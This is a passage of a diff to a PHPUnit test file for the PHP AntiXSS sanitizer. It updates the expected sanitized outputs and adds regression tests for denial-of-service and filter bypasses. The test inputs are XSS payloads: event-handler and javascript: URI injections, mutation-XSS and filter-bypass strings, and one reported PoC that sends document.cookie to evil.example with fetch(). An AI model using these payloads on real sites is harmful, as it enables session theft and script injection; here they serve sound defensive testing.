             '<a href="[a]java[b]script[c]:alert(1)">XXX</a>'                                                                                                                                                                                                                                                                                                                                                                                                                                                                                                                                                                                                                                                                                                                                                                                                                            => '<a href="">XXX</a>',
             '<form action="" method="post"> <input name="username" value="admin" /> <input name="password" type="password" value="secret" /> <input name="injected" value="injected" dirname="password" /> <input type="submit"> </form>'                                                                                                                                                                                                                                                                                                                                                                                                                                                                                                                                                                                                                                               => '&lt;form action="" method="post"&gt; &lt;input name="username" value="admin" /&gt; &lt;input name="password" type="password" value="secret" /&gt; &lt;input name="injected" value="injected" dirname="password" /&gt; &lt;input type="submit"&gt; &lt;/form&gt;',
             '<link rel="import" href="test.svg" />'                                                                                                                                                                                                                                                                                                                                                                                                                                                                                                                                                                                                                                                                                                                                                                                                                                     => '&lt;link rel="import" href="test.svg" /&gt;',
-            '<iframe srcdoc="&lt;img src&equals;x:x onerror&equals;alert&lpar;1&rpar;&gt;" />'                                                                                                                                                                                                                                                                                                                                                                                                                                                                                                                                                                                                                                                                                                                                                                                          => '&lt;iframe srcdoc="<img >" />',
+            '<iframe srcdoc="&lt;img src&equals;x:x onerror&equals;alert&lpar;1&rpar;&gt;" />'                                                                                                                                                                                                                                                                                                                                                                                                                                                                                                                                                                                                                                                                                                                                                                                          => '&lt;iframe  /&gt;',
             '<picture><source srcset="x"><img onerror="alert(1)"></picture>'                                                                                                                                                                                                                                                                                                                                                                                                                                                                                                                                                                                                                                                                                                                                                                                                            => '<picture>&lt;source srcset="x"&gt;<img ></picture>',
             '<picture><img srcset="x" onerror="alert(1)"></picture>'                                                                                                                                                                                                                                                                                                                                                                                                                                                                                                                                                                                                                                                                                                                                                                                                                    => '<picture><img srcset="x" ></picture>',
             '<img srcset=",,,,,x" onerror="alert(1)">'                                                                                                                                                                                                                                                                                                                                                                                                                                                                                                                                                                                                                                                                                                                                                                                                                                  => '<img srcset=",,,,,x" >',
             '<table background="javascript:alert(1)"></table>'                                                                                                                                                                                                                                                                                                                                                                                                                                                                                                                                                                                                                                                                                                                                                                                                                          => '<table background="(1)"></table>',
-            '<comment><img src="</comment><img src=x onerror=alert(1)//">'                                                                                                                                                                                                                                                                                                                                                                                                                                                                                                                                                                                                                                                                                                                                                                                                              => '<comment><img >&lt;img ">',
-            '<![><img src="]><img src=x onerror=alert(1)//">'                                                                                                                                                                                                                                                                                                                                                                                                                                                                                                                                                                                                                                                                                                                                                                                                                           => '<![><img >&lt;img ">', // up to Opera 11.52, FF 3.6.28
+            '<comment><img src="</comment><img src=x onerror=alert(1)//">'                                                                                                                                                                                                                                                                                                                                                                                                                                                                                                                                                                                                                                                                                                                                                                                                              => '<comment><img src="&lt;/comment>&lt;img ">',
+            '<![><img src="]><img src=x onerror=alert(1)//">'                                                                                                                                                                                                                                                                                                                                                                                                                                                                                                                                                                                                                                                                                                                                                                                                                           => '<![><img src="">', // up to Opera 11.52, FF 3.6.28
             '<svg><![CDATA[><image xlink:href="]]><img src=xx:x onerror=alert(2)//"></svg>'                                                                                                                                                                                                                                                                                                                                                                                                                                                                                                                                                                                                                                                                                                                                                                                             => '&lt;svg&gt;&lt;![CDATA[><image >&lt;/svg&gt;', // IE9+, FF4+, Opera 11.60+, Safari 4.0.4+, GC7+
             '<img src onerror /" \'"= alt=alert(1)//">'                                                                                                                                                                                                                                                                                                                                                                                                                                                                                                                                                                                                                                                                                                                                                                                                                                 => '<img >',
-            '?x=<img+src=x+onerror=`ö`-alert(1)>'                                                                                                                                                                                                                                                                                                                                                                                                                                                                                                                                                                                                                                                                                                                                                                                                                                       => '?x=<img+>', // Chrome 2016/07
+            '?x=<img+src=x+onerror=`ö`-alert(1)>'                                                                                                                                                                                                                                                                                                                                                                                                                                                                                                                                                                                                                                                                                                                                                                                                                                       => '?x=<img+src=x+>', // Chrome 2016/07
             '<audio src=data:;base64,//MUxHNtYWxsZXN0LW1wMy1ieS1AcWFi//MUxCc+Ij4vPlw+PHN2Zy9vbmxvYWQ9//MUxGFsZXJ0KCdAcWFiJyk7cWFiYW5k//MUxA oncanplay=XSS'                                                                                                                                                                                                                                                                                                                                                                                                                                                                                                                                                                                                                                                                                                                              => '&lt;audio ',
             '<meta http-equiv=x-ua-compatible content=ie=8>1<comment onresize=alert(1) contenteditable>1'                                                                                                                                                                                                                                                                                                                                                                                                                                                                                                                                                                                                                                                                                                                                                                               => '&lt;meta http-equiv=x-ua-compatible content=ie=8&gt;1<comment  contenteditable>1', // IE11
             '<?xml version="1.0" encoding="utf-8" ?><x:script
@@ -752,7 +1068,7 @@ xmlns:x="http://www.w3.org/1999/xhtml ">alert(1&#00000041;' => '&lt;?xml version
             '<!-- `<img/src=xx:xx onerror=alert(1)//--!>'                                                                                                                                                                               => '&lt;!-- `<img/>',
             '<title onpropertychange=alert(1)></title><title title=></title>'                                                                                                                                                           => '&lt;title &gt;&lt;/title&gt;&lt;title title=&gt;&lt;/title&gt;',
             '<​iframe src="data:text/html,&lt;iframe src=\'data:text/html,%26lt;iframe onload=alert(1)&gt;\'&gt;"></iframe>'                                                                                                            => '&lt; iframe src="data:text/html,&lt;iframe src=\'data:text/html,&lt;iframe &gt;\'>">&lt;/iframe&gt;',
-            '<!--<img src="--><​img src=x onerror=alert(1)//">'                                                                                                                                                                         => '&lt;!--<img >&lt; img src=x ">',
+            '<!--<img src="--><​img src=x onerror=alert(1)//">'                                                                                                                                                                         => '&lt;!--<img src="--&gt;&lt; img src=x ">',
             '<​frameset onload=alert(1)>'                                                                                                                                                                                               => '&lt; frameset &gt;',
             '<​body oninput=alert(1)><​input autofocus>'                                                                                                                                                                                => '&lt; body &gt;&lt; input autofocus&gt;',
             '<​video poster=javascript:alert(1)//></video>'                                                                                                                                                                             => '&lt; video poster=(1)//&gt;&lt;/video&gt;',
@@ -990,7 +1306,7 @@ org/xss.swf" AllowScriptAccess="always"&gt;&lt;/EMBED&gt;',
             '<x </onxxx=1 (closing tag)'    => '&lt;x &lt;/ (closing tag)',
             '<http://onxxx%3D1/ (URL)'      => '&lt;http:// (URL)',
             // Combo
-            '<x%2F1=">%22OnClick%3D1' => '<x/1=">"',
+            '<x%2F1=">%22OnClick%3D1' => '&lt;x/1=">"',
             // Location Based Payloads
             //
             // Location
@@ -1025,10 +1341,10 @@ textContent>click me!',
             '<svg onload=confirm()//'                                                                                                          => '&lt;svg ', // Without closing angular bracket (>)
             '<script src=//14.rs></script><svg onload=co\u006efirm()><svg onload=z=co\u006efir\u006d,z()>'                                     => '&lt;svg &gt;&lt;svg &gt;', // Without alert, confirm, prompt
             '<x onclick=confirm()>click here <x ondrag=aconfirm()>drag it'                                                                     => '<x >click here <x >drag it', // Without a Valid HTML tag
-            '<svg></p><style><a id="</style><img src=1 onerror=alert(1)>">'                                                                    => '&lt;svg&gt;</p>&lt;style&gt;<a >">', // DOMPurify 2.0.0 bypass using mutation XSS (2019) (https://research.securitum.com/dompurify-bypass-using-mxss/)
+            '<svg></p><style><a id="</style><img src=1 onerror=alert(1)>">'                                                                    => '&lt;svg&gt;</p>&lt;style&gt;<a id="&lt;/style&gt;&lt;img >">', // DOMPurify 2.0.0 bypass using mutation XSS (2019) (https://research.securitum.com/dompurify-bypass-using-mxss/)
             '<dETAILS%0aopen%0aonToGgle%0a=%0aa=prompt,a() x>'                                                                                 => "<dETAILS\nopen\n x>", // Akamai GHost XSS bypass (2018) (https://twitter.com/s0md3v/status/1056447131362324480)
 
-            '<iframe srcdoc=\'&lt;meta http-equiv="refresh" content="5;url=(link: https://www.google.com/) google.com " /&gt;&lt;script&gt;alert(document.domain + "\n\n" + document.cookie);</script>\'/>' => '&lt;iframe srcdoc=\'&lt;meta http-equiv="refresh" content="5;url=(link: https://www.google.com/) google.com " /&gt;\'/>', // MS Edge Iframe srcdoc UXSS POC (2018) (https://mobile.twitter.com/Windowsrcer/status/1071131620856320000?s=19)
+            '<iframe srcdoc=\'&lt;meta http-equiv="refresh" content="5;url=(link: https://www.google.com/) google.com " /&gt;&lt;script&gt;alert(document.domain + "\n\n" + document.cookie);</script>\'/>' => '&lt;iframe /&gt;', // MS Edge Iframe srcdoc UXSS POC (2018) (https://mobile.twitter.com/Windowsrcer/status/1071131620856320000?s=19)
 
             '%0ajavascript:`/*\"/*-->&lt;svg onload=\'/*</template></noembed></noscript></style></title></textarea></script><html onmouseover="/**/ alert()//\'">`' => "\n" . "/*\\\"/*-->&lt;svg ='/*</template></noembed>&lt;/noscript&gt;&lt;/style&gt;&lt;/title&gt;&lt;/textarea&gt;&lt;html &gt;`", // Awesome Polyglots (https://github.com/s0md3v/AwesomeXSS)
             '
@@ -1054,7 +1370,7 @@ textContent>click me!',
         $testArray = [
             '<DIV STYLE="background-image: url(&#1;javascript:alert(\'XSS\'))">'                                                      => '<DIV >',
             'If you like entities... <a href="javascript&colon;&apos;<script src=/&sol;&ETH;.pw&nvgt;</script&nvgt;&apos;">CLICK</a>' => 'If you like entities... <a href="\'⃒⃒\'">CLICK</a>', // https://twitter.com/0x6D6172696F/status/629754114084175872
-            '<iframe srcdoc="<svg onload=alert(1)&nvgt;"></iframe>'                                                                   => '&lt;iframe srcdoc="&lt;svg &gt;⃒">&lt;/iframe&gt;',
+            '<iframe srcdoc="<svg onload=alert(1)&nvgt;"></iframe>'                                                                   => '&lt;iframe &gt;&lt;/iframe&gt;',
             '<a href="javascript:&apos;<svg onload&equals;alert&lpar;1&rpar;&nvgt;&apos;">CLICK</a>'                                  => '<a href="">CLICK</a>',
         ];
 
@@ -1640,6 +1956,62 @@ nodeValue+outerHTML>/*click me', $str);
         );
     }
 
+    /**
+     * The attribute patterns of "_decode_entity()" and "_filter_attributes()" must not start at every char of a long
+     * attribute name, unquoted value or whitespace run: each start read the rest of it (quadratic runtime, > 20
+     * seconds for each of these 40 KB tags).
+     *
+     * INFO: only the PCRE interpreter is affected ("pcre.jit=0") and PHP caches compiled patterns, so this needs a
+     *       fresh process
+     *
+     * @runInSeparateProcess
+     *
+     * @preserveGlobalState disabled
+     *
+     * @return void
+     */
+    #[\PHPUnit\Framework\Attributes\RunInSeparateProcess]
+    #[\PHPUnit\Framework\Attributes\PreserveGlobalState(false)]
+    public function testAttributeRegexIsNotQuadraticWithoutPcreJit()
+    {
+        $longName = \str_repeat('x', 40000);
+        $longWhitespace = \str_repeat(' ', 40000);
+
+        $testArray = [
+            // "_decode_entity()": attribute name + unquoted attribute value
+            '<b ' . $longName . '=1>bold</b>'                  => '<b ' . $longName . '=1>bold</b>',
+            '<b title=' . $longName . ' id="1">bold</b>'       => '<b title=' . $longName . ' id="1">bold</b>',
+            // + "_filter_attributes()": attribute name + whitespace before the attribute name
+            '<a ' . $longName . '=1>bold</a>'                  => '<a >bold</a>',
+            '<a x' . $longWhitespace . 'y=1>bold</a>'          => '<a >bold</a>',
+            '<a ' . $longName . '="1">bold</a>'                => '<a ' . $longName . '="1">bold</a>',
+            '<a x' . $longWhitespace . 'y="1">bold</a>'        => '<a ' . $longWhitespace . 'y="1">bold</a>',
+            // the quoted attributes are still found from the first char of the name / of the whitespace before it
+            '<a  href="x"  title="y" data-x=1 >z</a>'          => '<a  href="x"  title="y">z</a>',
+            '<a ?x="1" xx=2 -y="2" z=\"3\">z</a>'              => '<a x="1" -y="2" z=\"3\">z</a>',
+            '<b x="1"y="2" z=\'3\'>x</b>'                      => '<b x="1"y="2" z=\'3\'>x</b>',
+            '<img src="a.png"  alt="é ü" width=10 height="1">' => '<img src="a.png"  alt="é ü" height="1">',
+        ];
+
+        $originalJit = \ini_get('pcre.jit');
+        \ini_set('pcre.jit', '0');
+
+        try {
+            foreach ($testArray as $before => $after) {
+                $start = \microtime(true);
+                $result = (new AntiXSS())->xss_clean($before);
+                $duration = \microtime(true) - $start;
+
+                static::assertSame($after, $result, 'testing: ' . \substr($before, 0, 50));
+                static::assertLessThan(5.0, $duration, 'testing: ' . \substr($before, 0, 50));
+            }
+        } finally {
+            if ($originalJit !== false) {
+                \ini_set('pcre.jit', (string) $originalJit);
+            }
+        }
+    }
+
     public function testUrls()
     {
         $testArray = [
@@ -1999,7 +2371,8 @@ nodeValue+outerHTML>/*click me', $str);
         static::assertSame('&lt;unclosedTag', (new AntiXSS())->xss_clean('<unclosedTag'));
         static::assertSame('&lt;blink&gt;', (new AntiXSS())->xss_clean('<blink>'));
         static::assertSame('<fubar>', (new AntiXSS())->xss_clean('<fubar>'));
-        static::assertSame('<img &svg="" src="x">', (new AntiXSS())->xss_clean('<img <svg=""> src="x">'));
+        // INFO: for the browser the tag ends behind '<svg=""' (an attribute name that starts with "<")
+        static::assertSame('<img svg=""> src="x">', (new AntiXSS())->xss_clean('<img <svg=""> src="x">'));
         static::assertSame('<img src="b on=">on=">"x ="alert&#40;1&#41;">', (new AntiXSS())->xss_clean('<img src="b on="<x">on=">"x onerror="alert(1)">'));
     }
 
@@ -2187,6 +2560,104 @@ nodeValue+outerHTML>/*click me', $str);
         return $tests;
     }
 
+    public function testEvilAttributesAfterGreaterThanSignInQuotedValueAreRemoved()
+    {
+        // INFO: a ">" inside of a quoted attribute value does not end the tag, so the attributes after it are
+        //       still attributes of this tag, e.g. a "style" for a full-page overlay
+        $testArray = [
+            '<a href="https://moelleken.org/"><p title=">" style="position:fixed;inset:0;z-index:99999">x</p></a>' => '<a href="https://moelleken.org/"><p title=">" >x</p></a>',
+            '<p title=\'a>b\' class="c" STYLE = \'position:fixed\'>x</p>'                                           => '<p title=\'a>b\' class="c" >x</p>',
+            '<p title=">" style=position:fixed;inset:0>x</p>'                                                       => '<p title=">" >x</p>',
+            '<p title=">"style="position:fixed">x</p>'                                                              => '<p title=">">x</p>',
+            '<p title=">" style="position:fixed" onfoo=1 style=\'inset:0\'>x</p>'                                   => '<p title=">"   >x</p>',
+            '<a 1=">" href="https://moelleken.org/" style="position:fixed;inset:0">x</a>'                           => '<a 1=">" href="https://moelleken.org/">x</a>',
+            '<img 1=">" src="https://moelleken.org/x.png" style="position:fixed;inset:0">'                          => '<img 1=">" src="https://moelleken.org/x.png" >',
+            '<template title=">" shadowrootmode="open"><h1>x</h1></template>'                                       => '<template title=">" ><h1>x</h1></template>',
+            // without a closing quote: up to the next whitespace or ">", like without the ">" in the value before
+            '<p title=">" style="position:fixed; inset:0>x</p>'                                                     => '<p title=">"  inset:0>x</p>',
+            '<p title="-" style="position:fixed; inset:0>x</p>'                                                     => '<p title="-"  inset:0>x</p>',
+        ];
+
+        foreach ($testArray as $before => $after) {
+            $antiXss = new AntiXSS();
+            static::assertSame($after, $antiXss->xss_clean($before), 'testing: ' . $before);
+            static::assertTrue($antiXss->isXssFound(), 'testing: ' . $before);
+        }
+
+        foreach (self::antiXssPrivateStringList('_evil_attributes_regex') as $attribute) {
+            foreach ([$attribute, \strtoupper($attribute)] as $name) {
+                $antiXss = new AntiXSS();
+                static::assertSame('<foo title=">" >ok</foo>', $antiXss->xss_clean('<foo title=">" ' . $name . '="x">ok</foo>'), 'testing: ' . $name);
+                static::assertTrue($antiXss->isXssFound(), 'testing: ' . $name);
+            }
+        }
+
+        // more attributes than the scan collects: the fallback removes them, too
+        $antiXss = new AntiXSS();
+        static::assertSame(
+            \str_repeat('<p title=">" >', 10002),
+            $antiXss->xss_clean(\str_repeat('<p title=">" style="top:0">', 10002))
+        );
+        static::assertTrue($antiXss->isXssFound());
+
+        // text, attribute values and attributes without a value are kept
+        $testArray = [
+            '<p title="a > b">the writing style = terse</p>',
+            '<p title=">" lang="en">style="position:fixed"</p>',
+            '<p title="> style=position:fixed">x</p>',
+            '<p title=">" style>x</p>',
+        ];
+
+        foreach ($testArray as $harmless) {
+            $antiXss = new AntiXSS();
+            static::assertSame($harmless, $antiXss->xss_clean($harmless));
+            static::assertFalse($antiXss->isXssFound(), 'testing: ' . $harmless);
+        }
+
+        // "removeEvilAttributes()" / "addEvilAttributes()" are used for these attributes, too
+        $antiXss = (new AntiXSS())->removeEvilAttributes(['style']);
+        static::assertSame('<p title=">" style="color:red" >x</p>', $antiXss->xss_clean('<p title=">" style="color:red" shadowrootmode="open">x</p>'));
+
+        $antiXss = (new AntiXSS())->addEvilAttributes(['data-foo']);
+        static::assertSame('<p title=">" >x</p>', $antiXss->xss_clean('<p title=">" DATA-FOO="1">x</p>'));
+        static::assertTrue($antiXss->isXssFound());
+    }
+
+    public function testQuotedGreaterThanUsesCurrentAttributeSettingsOnEachCall()
+    {
+        $antiXss = new AntiXSS();
+        $input = '<p title=">" DATA-FOO="1">x</p>';
+
+        static::assertSame($input, $antiXss->xss_clean($input));
+        static::assertFalse($antiXss->isXssFound());
+
+        $antiXss->addEvilAttributes(['data-foo']);
+        static::assertSame('<p title=">" >x</p>', $antiXss->xss_clean($input));
+        static::assertTrue($antiXss->isXssFound());
+
+        $antiXss->removeEvilAttributes(['data-foo']);
+        static::assertSame($input, $antiXss->xss_clean($input));
+        static::assertFalse($antiXss->isXssFound());
+    }
+
+    public function testQuotedGreaterThanInNestedArrayPreservesDetectionAcrossSiblings()
+    {
+        $antiXss = new AntiXSS();
+        $safe = '<p title=">" lang="en">style="position:fixed"</p>';
+        $input = [
+            'content' => ['<p title=">" style=position:fixed;inset:0>x</p>', $safe],
+            'footer'  => $safe,
+        ];
+        $expected = $input;
+        $expected['content'][0] = '<p title=">" >x</p>';
+
+        static::assertSame($expected, $antiXss->xss_clean($input));
+        static::assertTrue($antiXss->isXssFound());
+
+        static::assertSame($expected, $antiXss->xss_clean($expected));
+        static::assertFalse($antiXss->isXssFound());
+    }
+
     /**
      * @return string[]
      */
@@ -2302,7 +2773,7 @@ nodeValue+outerHTML>/*click me', $str);
             ],
             [
                 '< $2.20< <script< >alert(0);//<</ script >',
-                '&lt; $2.20&lt; ',
+                '< $2.20< ',
                 'script',
                 'HTML tag stripping evasion -- double opening brackets + x.',
             ],
@@ -2366,7 +2837,7 @@ nodeValue+outerHTML>/*click me', $str);
             ],
             [
                 '<!--[if true]><script>alert(0)</script><![endif]-->',
-                '&lt;!--[if true]><![endif]--&gt;',
+                '&lt;!--[if true]>&lt;![endif]--&gt;',
                 'script',
                 'HTML tag stripping evasion -- script within a comment.',
             ],
@@ -2649,6 +3120,84 @@ nodeValue+outerHTML>/*click me', $str);
         static::assertTrue($antiXss->isXssFound());
     }
 
+    public function testNestedCleanOfAttributeValuesIsNotRepeatedOnEveryPass()
+    {
+        // only one escape step of "%25u0025...u0041" is decoded per pass, and every pass cleaned the (unchanged)
+        // "title" value again, on every nesting level: ~26 seconds for these 1264 bytes
+        $slowTag = static function ($lt, $gt) {
+            return $lt . 'b %25' . \str_repeat('u0025', 78) . 'u0041' . $gt;
+        };
+        $innermost = $slowTag('%25u003C', '%25u003E');
+        $inner = "%u003Cb title='" . $innermost . "'%u003E" . $slowTag('%u003C', '%u003E');
+        $str = '<b title="' . $inner . '">' . $slowTag('<', '>');
+
+        $antiXss = new AntiXSS();
+        $start = \microtime(true);
+        $result = $antiXss->xss_clean($str);
+        static::assertLessThan(5.0, \microtime(true) - $start);
+        // INFO: the string needs more passes than "MAX_MAIN_LOOP_PASSES", so only plain text is kept (fail closed)
+        static::assertSame(\strlen($result), \strcspn($result, '<>"\'&=:'));
+        static::assertTrue($antiXss->isXssFound());
+
+        // the clones use the cache of the "xss_clean()"-call, too: at most one result per nesting level and pass
+        // (the values change while the main loop still decodes them)
+        //
+        // INFO: "xss_clean()" releases the cache at its end, so the passes of its main loop are run here
+        $antiXss = new AntiXSS();
+        $strPass = $str;
+        $passes = 0;
+        do {
+            $strBefore = $strPass;
+            $strPass = $this->invokeMethod($antiXss, '_do', [$strPass]);
+        } while ($strBefore !== $strPass && ++$passes <= 12);
+        $cacheCount = \count($this->invokeProperty($antiXss, '_cache_nested_clean'));
+        static::assertGreaterThan(0, $cacheCount);
+        static::assertLessThanOrEqual(2 * 11, $cacheCount);
+    }
+
+    public function testNestedCleanResultsDependOnTheSettingsAndTheNestingDepth()
+    {
+        // INFO: "%u003Cfoo%u003E" is only decoded (and checked) in the nested call for the attribute value
+        $antiXss = new AntiXSS();
+        foreach (['<b title="%u003Cfoo%u003E">x</b>', '<a href="%u003Cfoo%u003E">x</a>'] as $str) {
+            static::assertSame($str, $antiXss->xss_clean($str));
+            static::assertFalse($antiXss->isXssFound());
+        }
+
+        // the settings can be changed between two calls
+        $antiXss->addEvilHtmlTags(['foo']);
+        static::assertSame('<b title="&lt;foo&gt;">x</b>', $antiXss->xss_clean('<b title="%u003Cfoo%u003E">x</b>'));
+        static::assertTrue($antiXss->isXssFound());
+        static::assertSame('<a href="">x</a>', $antiXss->xss_clean('<a href="%u003Cfoo%u003E">x</a>'));
+        static::assertTrue($antiXss->isXssFound());
+
+        // the same value is kept as "title", but it is nested too deeply (fail closed) as "title" inside of "alt"
+        $value = '%u003Ca href=%u0022x y%u0022%u003E';
+        $nested = "%u003Cb title='" . \str_replace('%u', '%25u', $value) . "'%u003E";
+        $antiXss = new AntiXSS();
+        static::assertSame(
+            '<b title="' . $value . '" alt="&lt;b title=\'&lt;a "">\'>">',
+            $antiXss->xss_clean('<b title="' . $value . '" alt="' . $nested . '">')
+        );
+        static::assertTrue($antiXss->isXssFound());
+    }
+
+    public function testNestedCleanCacheIsLimited()
+    {
+        $antiXss = new AntiXSS();
+        $max = (new \ReflectionClassConstant(AntiXSS::class, 'MAX_NESTED_CLEAN_CACHE_SIZE'))->getValue();
+
+        for ($i = 0; $i < $max + 10; ++$i) {
+            $this->invokeMethod($antiXss, '_nested_clean', [(string) $i]);
+        }
+        static::assertCount($max, $this->invokeProperty($antiXss, '_cache_nested_clean'));
+
+        // a value that does not fit into the cache anymore is cleaned like before
+        static::assertFalse($this->invokeMethod($antiXss, '_nested_clean', ['foo']));
+        static::assertSame('eval&#40;1&#41;', $this->invokeMethod($antiXss, '_nested_clean', ['eval(1)']));
+        static::assertCount($max, $this->invokeProperty($antiXss, '_cache_nested_clean'));
+    }
+
     /**
      * Under an artificially tiny "pcre.backtrack_limit", "preg_replace()" /
      * "preg_replace_callback()" can return null instead of a sanitized result
@@ -2684,6 +3233,50 @@ nodeValue+outerHTML>/*click me', $str);
         } finally {
             if ($originalBacktrackLimit !== false) {
                 \ini_set('pcre.backtrack_limit', (string) $originalBacktrackLimit);
+            }
+        }
+    }
+
+    /**
+     * "_decode_entity()" collects the quoted attributes of a tag in a loop. A value that is longer than the
+     * "pcre.backtrack_limit" lets that "preg_match()" fail, and this must not be taken for "no more attributes":
+     * before, the attributes behind such a value were never decoded, so that an entity-encoded "javascript:" was
+     * returned unchanged and was not reported as XSS (with the stock limit of 1000000: a value of about 1 MB).
+     *
+     * INFO: a moderate limit keeps the input small, the first length is the control below the limit
+     */
+    public function testAttributesBehindValueLongerThanBacktrackLimitAreDecoded()
+    {
+        $backtrackLimit = 10000;
+        $originalBacktrackLimit = \ini_get('pcre.backtrack_limit');
+
+        foreach (['"', '\''] as $quote) {
+            foreach ([$backtrackLimit - 100, $backtrackLimit + 100] as $length) {
+                $before = \str_replace(
+                    '"',
+                    $quote,
+                    '<area shape="default" title="' . \str_repeat('x', $length) . '" href="&#106;avascript:alert`1`">'
+                );
+                $message = 'quote: ' . $quote . ', length: ' . $length;
+
+                try {
+                    \ini_set('pcre.backtrack_limit', (string) $backtrackLimit);
+
+                    $antiXss = new AntiXSS();
+                    $after = $antiXss->xss_clean($before);
+                } finally {
+                    if ($originalBacktrackLimit !== false) {
+                        \ini_set('pcre.backtrack_limit', (string) $originalBacktrackLimit);
+                    }
+                }
+
+                static::assertTrue($antiXss->isXssFound(), $message);
+                static::assertNotSame($before, $after, $message);
+                // INFO: decoded like in the browser, so this does not depend on which step removed it
+                static::assertFalse(
+                    \stripos(\html_entity_decode($after, \ENT_QUOTES | \ENT_HTML5, 'UTF-8'), 'javascript:') !== false,
+                    $message
+                );
             }
         }
     }
@@ -2748,6 +3341,76 @@ nodeValue+outerHTML>/*click me', $str);
         );
     }
 
+    /**
+     * The UTF-8 clean-up at the start of "xss_clean()" must fail closed, if PCRE fails in the vendor method:
+     * without "ext-mbstring", "UTF8::replace_diamond_question_mark()" uses "UTF8::clean()", which casts a failed
+     * "preg_replace()" to "", so that the string was erased before the backup in "_do()" and "xss_clean()"
+     * returned the original, unchecked input (with "isXssFound() === false").
+     *
+     * INFO: in a separate process, because the support info of "UTF8" is changed here and so that the vendor
+     *       pattern is compiled with the given "pcre.jit" setting
+     *
+     * @dataProvider provideJitSettingsForUtf8CleanUp
+     *
+     * @runInSeparateProcess
+     *
+     * @preserveGlobalState disabled
+     *
+     * @param string $jit
+     *
+     * @return void
+     */
+    #[DataProvider('provideJitSettingsForUtf8CleanUp')]
+    #[\PHPUnit\Framework\Attributes\RunInSeparateProcess]
+    #[\PHPUnit\Framework\Attributes\PreserveGlobalState(false)]
+    public function testUtf8CleanUpFailsClosedIfPcreFails($jit)
+    {
+        // the vendor method uses PCRE only without "ext-mbstring", so that path is forced here
+        UTF8::checkForSupport();
+        $property = new \ReflectionProperty(UTF8::class, 'SUPPORT');
+        if (\PHP_VERSION_ID < 80100) {
+            $property->setAccessible(true);
+        }
+        $property->setValue(null, ['mbstring' => false] + $property->getValue());
+
+        // INFO: 100 multi-byte chars in a row, so that one match of the vendor pattern needs more than 100 steps,
+        //       with and without the JIT
+        $script = '<script>alert(1)</script>';
+        $payload = \str_repeat('€', 100) . $script;
+
+        $originalJit = \ini_get('pcre.jit');
+        $originalBacktrackLimit = \ini_get('pcre.backtrack_limit');
+        \ini_set('pcre.jit', $jit);
+        \ini_set('pcre.backtrack_limit', '100');
+        try {
+            $antiXss = new AntiXSS();
+            $result = $antiXss->xss_clean($payload);
+            $xssFound = $antiXss->isXssFound();
+        } finally {
+            \ini_set('pcre.jit', (string) $originalJit);
+            \ini_set('pcre.backtrack_limit', (string) $originalBacktrackLimit);
+        }
+
+        static::assertFalse(\stripos($result, '<script'), $result);
+        static::assertTrue($xssFound);
+
+        // with the default limit, the padding is kept and only the script is removed
+        $antiXss = new AntiXSS();
+        static::assertSame(\str_repeat('€', 100), $antiXss->xss_clean($payload));
+        static::assertTrue($antiXss->isXssFound());
+    }
+
+    /**
+     * @return array<string, array{0: string}>
+     */
+    public static function provideJitSettingsForUtf8CleanUp(): array
+    {
+        return [
+            'pcre.jit=0' => ['0'],
+            'pcre.jit=1' => ['1'],
+        ];
+    }
+
     public function testJsRemovalCallbackHandlesEmptyMatchDefensively()
     {
         $antiXss = new AntiXSS();
@@ -2757,6 +3420,49 @@ nodeValue+outerHTML>/*click me', $str);
         }
 
         static::assertSame('', $method->invoke($antiXss, ['', 'href="javascript:alert(1)"'], 'href'));
+    }
+
+    /**
+     * Many "href=" (or "src=") in one tag: the js-callback filter of "_js_removal_callback()" did try every one
+     * of them as a match start and each one did scan the rest of the tag again, so that 49 KB took ~26 seconds
+     * without the PCRE-JIT (quadratic).
+     *
+     * INFO: the pattern may already be compiled with the JIT in this process, so this needs a fresh process
+     *
+     * @runInSeparateProcess
+     *
+     * @preserveGlobalState disabled
+     *
+     * @return void
+     */
+    #[\PHPUnit\Framework\Attributes\RunInSeparateProcess]
+    #[\PHPUnit\Framework\Attributes\PreserveGlobalState(false)]
+    public function testDosManyLinkAttributesInOneTagWithoutPcreJit()
+    {
+        $originalJit = \ini_get('pcre.jit');
+        \ini_set('pcre.jit', '0');
+
+        try {
+            foreach (['<a ' => 'href=', '<img ' => 'src=', '<video ' => 'src='] as $tag => $attribute) {
+                $start = \microtime(true);
+                (new AntiXSS())->xss_clean($tag . \str_repeat($attribute, 9800) . '>');
+                static::assertLessThan(5.0, \microtime(true) - $start, $tag . $attribute);
+            }
+
+            // the filter itself is unchanged: a js-callback behind the attribute is still found (also if the
+            // attribute is repeated), and only behind the attribute
+            static::assertSame('<img src="">', (new AntiXSS())->xss_clean('<img src="foo bar" alt="location.hash">'));
+            static::assertSame(
+                '<a href="">x</a>',
+                (new AntiXSS())->xss_clean('<a href="foo bar" href="baz qux" title="window.name">x</a>')
+            );
+            static::assertSame(
+                '<a title="window.name" href="foo bar">x</a>',
+                (new AntiXSS())->xss_clean('<a title="window.name" href="foo bar">x</a>')
+            );
+        } finally {
+            \ini_set('pcre.jit', (string) $originalJit);
+        }
     }
 
     public function testUtf7CallbackBackReencodesTrailingBytes()
@@ -2858,6 +3564,76 @@ nodeValue+outerHTML>/*click me', $str);
         $antiXss = new AntiXSS();
         static::assertSame('Safari fires ongesturestart events', $antiXss->xss_clean('Safari fires ongesturestart events'));
         static::assertFalse($antiXss->isXssFound());
+    }
+
+    public function testAttributesBehindEncodedMarkupInTheOriginal()
+    {
+        // Reported PoC: "&#62;" is a ">" in the decoded copy (so that the tag ends there), but for the browser it is
+        // only the value of "class", so that "style" and the event handler are attributes in the original
+        $antiXss = new AntiXSS();
+        static::assertSame(
+            '<p class=&#62;  >read more</p>',
+            $antiXss->xss_clean('<p class=&#62; style=position:fixed;inset:0 onwebkitmouseforcewillbegin=fetch(`//evil.example/`+document[`cookie`])>read more</p>')
+        );
+        static::assertTrue($antiXss->isXssFound());
+
+        // in the normalized / decoded copy these are a quote, a ">" or a space, but in the original (that is returned,
+        // if nothing was found) they are only a part of an attribute value, so that the next attribute is a real one
+        $quotes = ['&quot;', '&#34;', '&#x22', '%22', '\\u0022', '+ACI-', "\u{a0}\"", "\u{200b}\"", '%00"', '%0C"', "\xFF\""];
+        $gts = ['&#62;', '&#x3e', '&GT;', '%3E', '%253E', '\\u003e', '+AD4-'];
+
+        foreach (['ongesturestart=alert`1`', 'onwebkitmouseforcewillbegin=alert`1`', 'style=position:fixed', 'shadowrootmode=open'] as $attribute) {
+            $name = \explode('=', $attribute)[0];
+
+            $payloads = ['<area =&gt;/' . $attribute . ' '];
+            foreach ($gts as $gt) {
